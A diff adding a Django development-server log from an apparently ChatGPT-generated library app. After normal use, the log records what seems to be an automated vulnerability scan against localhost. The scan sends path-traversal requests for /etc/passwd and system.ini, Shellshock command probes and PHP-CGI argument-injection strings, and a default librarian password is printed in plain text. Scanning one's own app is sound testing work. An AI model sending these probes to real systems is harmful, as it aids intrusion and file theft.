@@ -1,0 +1,2336 @@
+Operations to perform:
+  Apply all migrations: admin, auth, biblioteca, contenttypes, sessions
+Running migrations:
+  Applying contenttypes.0001_initial... OK
+  Applying auth.0001_initial... OK
+  Applying admin.0001_initial... OK
+  Applying admin.0002_logentry_remove_auto_add... OK
+  Applying admin.0003_logentry_add_action_flag_choices... OK
+  Applying contenttypes.0002_remove_content_type_name... OK
+  Applying auth.0002_alter_permission_name_max_length... OK
+  Applying auth.0003_alter_user_email_max_length... OK
+  Applying auth.0004_alter_user_username_opts... OK
+  Applying auth.0005_alter_user_last_login_null... OK
+  Applying auth.0006_require_contenttypes_0002... OK
+  Applying auth.0007_alter_validators_add_error_messages... OK
+  Applying auth.0008_alter_user_username_max_length... OK
+  Applying auth.0009_alter_user_last_name_max_length... OK
+  Applying auth.0010_alter_group_name_max_length... OK
+  Applying auth.0011_update_proxy_permissions... OK
+  Applying auth.0012_alter_user_first_name_max_length... OK
+  Applying biblioteca.0001_initial... OK
+  Applying sessions.0001_initial... OK
+
+Bibliotecário inicial:
+Usuário: bibliotecario
+Senha: Biblioteca@2026
+Watching for file changes with StatReloader
+Performing system checks...
+
+System check identified no issues (0 silenced).
+[mascarado]
+Django version 5.2.18, using settings 'config.settings'
+Starting development server at http://127.0.0.1:8000/
+Quit the server with CTRL-BREAK.
+
+WARNING: This is a development server. Do not use it in a production setting. Use a production WSGI or ASGI server instead.
+For more information on production servers see: https://docs.djangoproject.com/en/5.2/howto/deployment/
+[mascarado] "GET /cadastro/ HTTP/1.1" 200 4612
+[mascarado] "POST /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4031
+[mascarado] "GET /cadastro/ HTTP/1.1" 200 4612
+[mascarado] "POST /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4031
+[mascarado] "GET /login/ HTTP/1.1" 200 3668
+[mascarado] "POST /login/ HTTP/1.1" 302 0
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4239
+[mascarado] "GET /livros/novo/ HTTP/1.1" 200 4593
+[mascarado] "POST /livros/novo/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4788
+[mascarado] "GET /livros/novo/ HTTP/1.1" 200 4593
+[mascarado] "POST /livros/novo/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 5304
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 200 4990
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 200 4990
+[mascarado] "POST /livros/emprestimos/novo/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 4730
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 200 4990
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 200 4990
+[mascarado] "POST /livros/emprestimos/novo/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 5323
+[mascarado] "GET /login/ HTTP/1.1" 200 3668
+[mascarado] "POST /login/ HTTP/1.1" 302 0
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Not Found: /livros/1
+Not Found: /robots.txt
+Not Found: /sitemap.xml
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+[mascarado] "GET /livros HTTP/1.1" 301 0
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+[mascarado] "GET /cadastro HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+[mascarado] "GET /sitemap.xml HTTP/1.1" 404 3820
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos HTTP/1.1" 301 0
+Forbidden: /livros/1/editar/
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1/devolver HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/novo HTTP/1.1" 301 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+Forbidden: /livros/emprestimos/novo/
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+Not Found: /editar/
+Not Found: /devolver/
+Not Found: /excluir/
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+[mascarado] "GET /devolver/ HTTP/1.1" 404 3814
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Not Found: /1145228150796233982
+[mascarado] "GET /1145228150796233982 HTTP/1.1" 404 3844
+Not Found: /cadastro/8558174621682522235
+[mascarado] "GET /cadastro/8558174621682522235 HTTP/1.1" 404 3871
+Not Found: /devolver/62681603005408358
+[mascarado] "GET /devolver/62681603005408358 HTTP/1.1" 404 3865
+Not Found: /editar/660067536124574236
+[mascarado] "GET /editar/660067536124574236 HTTP/1.1" 404 3862
+Not Found: /excluir/3873121302806770996
+[mascarado] "GET /excluir/3873121302806770996 HTTP/1.1" 404 3868
+Not Found: /livros/6085343607305850468
+[mascarado] "GET /livros/6085343607305850468 HTTP/1.1" 404 5659
+Not Found: /livros/1/5821650349007480916
+[mascarado] "GET /livros/1/5821650349007480916 HTTP/1.1" 404 5665
+Not Found: /livros/1/editar/4441147782850580045
+[mascarado] "GET /livros/1/editar/4441147782850580045 HTTP/1.1" 404 5686
+Not Found: /livros/1/excluir/7778125644901620705
+[mascarado] "GET /livros/1/excluir/7778125644901620705 HTTP/1.1" 404 5689
+Not Found: /livros/emprestimos/3513598543783763570
+[mascarado] "GET /livros/emprestimos/3513598543783763570 HTTP/1.1" 404 5695
+Not Found: /livros/emprestimos/1/6926756415180947725
+[mascarado] "GET /livros/emprestimos/1/6926756415180947725 HTTP/1.1" 404 5701
+Not Found: /livros/emprestimos/1/devolver/528952563089954861
+[mascarado] "GET /livros/emprestimos/1/devolver/528952563089954861 HTTP/1.1" 404 5725
+Not Found: /livros/emprestimos/novo/3918668716453102884
+[mascarado] "GET /livros/emprestimos/novo/3918668716453102884 HTTP/1.1" 404 5710
+Not Found: /livros/novo/1700611109106790999
+[mascarado] "GET /livros/novo/1700611109106790999 HTTP/1.1" 404 5674
+Not Found: /login/1342368828375575097
+[mascarado] "GET /login/1342368828375575097 HTTP/1.1" 404 3862
+Not Found: /senha/9137181845932371673
+[mascarado] "GET /senha/9137181845932371673 HTTP/1.1" 404 3862
+Not Found: /senha/redefinir/3016234692595555592
+[mascarado] "GET /senha/redefinir/3016234692595555592 HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/concluido/915842018019030585
+[mascarado] "GET /senha/redefinir/concluido/915842018019030585 HTTP/1.1" 404 3919
+Not Found: /senha/redefinir/enviado/380890928519125050
+[mascarado] "GET /senha/redefinir/enviado/380890928519125050 HTTP/1.1" 404 3913
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /livros/?q=c%3A%2FWindows%2Fsystem.ini HTTP/1.1" 200 3936
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2FWindows%2Fsystem.ini HTTP/1.1" 200 3981
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=c%3A%5CWindows%5Csystem.ini HTTP/1.1" 200 3936
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5CWindows%5Csystem.ini HTTP/1.1" 200 3981
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%2Fetc%2Fpasswd HTTP/1.1" 200 3926
+[mascarado] "GET /livros/?q=..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1" 200 3973
+[mascarado] "GET /livros/?q=%2F HTTP/1.1" 200 3916
+[mascarado] "GET /livros/?q=..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F HTTP/1.1" 200 3963
+[mascarado] "GET /livros/?q=c%3A%2F HTTP/1.1" 200 3918
+[mascarado] "GET /livros/?q=c%3A%5C HTTP/1.1" 200 3918
+[mascarado] "GET /livros/?q=WEB-INF%2Fweb.xml HTTP/1.1" 200 3930
+[mascarado] "GET /livros/?q=WEB-INF%5Cweb.xml HTTP/1.1" 200 3930
+[mascarado] "GET /livros/?q=%2FWEB-INF%2Fweb.xml HTTP/1.1" 200 3931
+[mascarado] "GET /livros/?q=%5CWEB-INF%5Cweb.xml HTTP/1.1" 200 3931
+[mascarado] "GET /livros/?q=thishouldnotexistandhopefullyitwillnot HTTP/1.1" 200 3953
+Not Found: /devolver
+[mascarado] "GET /livros/?q=http%3A%2F%2Fwww.google.com%2F HTTP/1.1" 200 3937
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=http%3A%2F%2Fwww.google.com%3A80%2F HTTP/1.1" 200 3940
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=http%3A%2F%2Fwww.google.com HTTP/1.1" 200 3936
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /livros/?q=http%3A%2F%2Fwww.google.com%2Fsearch%3Fq%3DZAP HTTP/1.1" 200 3949
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=http%3A%2F%2Fwww.google.com%3A80%2Fsearch%3Fq%3DZAP HTTP/1.1" 200 3952
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=www.google.com%2F HTTP/1.1" 200 3930
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=www.google.com%3A80%2F HTTP/1.1" 200 3933
+[mascarado] "GET /livros/?q=www.google.com HTTP/1.1" 200 3929
+[mascarado] "GET /livros/?q=www.google.com%2Fsearch%3Fq%3DZAP HTTP/1.1" 200 3942
+[mascarado] "GET /livros/?q=www.google.com%3A80%2Fsearch%3Fq%3DZAP HTTP/1.1" 200 3945
+Not Found: /WEB-INF/web.xml
+[mascarado] "GET /WEB-INF/web.xml HTTP/1.1" 404 3832
+Not Found: /WEB-INF/applicationContext.xml
+[mascarado] "GET /WEB-INF/applicationContext.xml HTTP/1.1" 404 3877
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /WEB-INF/classes/web/xml.class
+[mascarado] "GET /WEB-INF/classes/web/xml.class HTTP/1.1" 404 3874
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /WEB-INF/classes/0/5em.class
+[mascarado] "GET /livros/?q=%28%29+%7B+%3A%3B%7D%3B+echo+%27x-powered-by%3A+ShellShock-Vulnerable%27 HTTP/1.1" 200 3977
+[mascarado] "GET /WEB-INF/classes/0/5em.class HTTP/1.1" 404 3868
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+Not Found: /WEB-INF/classes/pre/exception_value.class
+[mascarado] "GET /WEB-INF/classes/pre/exception_value.class HTTP/1.1" 404 3910
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /WEB-INF/classes/1/5em.class
+[mascarado] "GET /WEB-INF/classes/1/5em.class HTTP/1.1" 404 3868
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+Not Found: /WEB-INF/classes/127/0/0/1.class
+[mascarado] "GET /livros/?q=%28%29+%7B+%3A%3B%7D%3B+%2Fbin%2Fsleep+15 HTTP/1.1" 200 3938
+[mascarado] "GET /WEB-INF/classes/127/0/0/1.class HTTP/1.1" 404 3880
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+Not Found: /WEB-INF/classes/config/urls.class
+[mascarado] "GET /WEB-INF/classes/config/urls.class HTTP/1.1" 404 3886
+Not Found: /WEB-INF/classes/applicationContext/xml.class
+[mascarado] "GET /WEB-INF/classes/applicationContext/xml.class HTTP/1.1" 404 3919
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] code 400, message Bad request version ('¼+\x92¨H\x97Ï½9\x04Ì\x16')
+[mascarado] You're accessing the development server over HTTPS, but it only supports HTTP.
+[mascarado] code 400, message Bad request version ('¼+\x92¨H\x97Ï½9\x04Ì\x16')
+[mascarado] You're accessing the development server over HTTPS, but it only supports HTTP.
+[mascarado] code 400, message Bad request version ('¼+\x92¨H\x97Ï½9\x04Ì\x16')
+[mascarado] You're accessing the development server over HTTPS, but it only supports HTTP.
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+[mascarado] "GET /cadastro?-s HTTP/1.1" 301 0
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /senha/redefinir/concluido/?-s HTTP/1.1" 200 3411
+[mascarado] "GET /login/?-s HTTP/1.1" 200 4015
+[mascarado] "GET /senha/redefinir/?-s HTTP/1.1" 200 3788
+[mascarado] "GET /senha/redefinir/enviado/?-s HTTP/1.1" 200 3583
+[mascarado] "GET /?-s HTTP/1.1" 302 0
+Not Found: /excluir
+[mascarado] "GET /cadastro/?-s HTTP/1.1" 302 0
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /?-s HTTP/1.1" 302 0
+[mascarado] "GET /livros/?-s HTTP/1.1" 200 4307
+[mascarado] "GET /livros/emprestimos?-s HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/editar?-s HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/novo?-s HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/?-s HTTP/1.1" 200 3980
+[mascarado] "GET /livros/novo?-s HTTP/1.1" 301 0
+[mascarado] "GET /livros?-s HTTP/1.1" 301 0
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/excluir?-s HTTP/1.1" 301 0
+[mascarado] "GET /livros/?-s HTTP/1.1" 200 4307
+[mascarado] "GET /livros/emprestimos/1/devolver?-s HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /login?-s HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir?-s HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido?-s HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado?-s HTTP/1.1" 301 0
+Forbidden (CSRF token missing.): /senha/redefinir/concluido/
+Forbidden (CSRF token missing.): /senha/redefinir/enviado/
+Forbidden (CSRF token missing.): /senha/redefinir/
+[mascarado] "POST /senha/redefinir/concluido/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /senha/redefinir/enviado/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /login/
+[mascarado] "POST /senha/redefinir/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/novo/
+Forbidden (CSRF token missing.): /livros/emprestimos/novo/
+[mascarado] "POST /login/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /livros/novo/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Not Found: /livros/1
+Forbidden (CSRF token missing.): /senha/redefinir/concluido/
+Forbidden (CSRF token missing.): /senha/redefinir/enviado/
+Forbidden (CSRF token missing.): /login/
+[mascarado] "POST /livros/1?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 404 5666
+[mascarado] "POST /livros/emprestimos/novo/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /senha/redefinir/concluido/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/emprestimos/
+Forbidden (CSRF token missing.): /livros/emprestimos/1/devolver/
+[mascarado] "POST /senha/redefinir/enviado/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/novo/
+[mascarado] "POST /login/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/1/excluir/
+Not Found: /livros/1
+[mascarado] "POST /livros/emprestimos/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/emprestimos/novo/
+[mascarado] "POST /livros/emprestimos/1/devolver/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/
+[mascarado] "POST /livros/1/excluir/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/1/editar/
+[mascarado] "POST /livros/novo/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /livros/1?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 404 5666
+[mascarado] "POST /livros/emprestimos/novo/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/emprestimos/1/devolver/
+[mascarado] "POST /livros/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /livros/1/editar/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/emprestimos/
+Forbidden (CSRF token missing.): /livros/
+[mascarado] "POST /livros/emprestimos/1/devolver/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Not Found: /excluir/
+Forbidden (CSRF token missing.): /livros/
+[mascarado] "POST /livros/emprestimos/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/1/excluir/
+[mascarado] "POST /excluir/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 404 3872
+Not Found: /editar/
+Forbidden (CSRF token missing.): /livros/1/editar/
+[mascarado] "POST /livros/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /livros/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /editar/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 404 3869
+[mascarado] "POST /livros/1/excluir/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /livros/1/editar/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/
+Forbidden (CSRF token missing.): /senha/redefinir/
+Not Found: /excluir/
+[mascarado] "POST /livros/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+[mascarado] "POST /senha/redefinir/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 403 2492
+Not Found: /editar/
+[mascarado] "POST /excluir/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 404 3872
+[mascarado] "POST /editar/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 404 3869
+Internal Server Error: /livros
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 500 81070
+Internal Server Error: /livros/1/editar
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/1/editar/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros/1/editar?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 500 81214
+Internal Server Error: /livros
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 500 81059
+Internal Server Error: /livros/1/editar
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/1/editar/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros/1/editar?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input HTTP/1.1" 500 81203
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=4914793364434406529.owasp.org HTTP/1.1" 200 3944
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=https%3A%2F%2F4914793364434406529.owasp.org HTTP/1.1" 200 3952
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
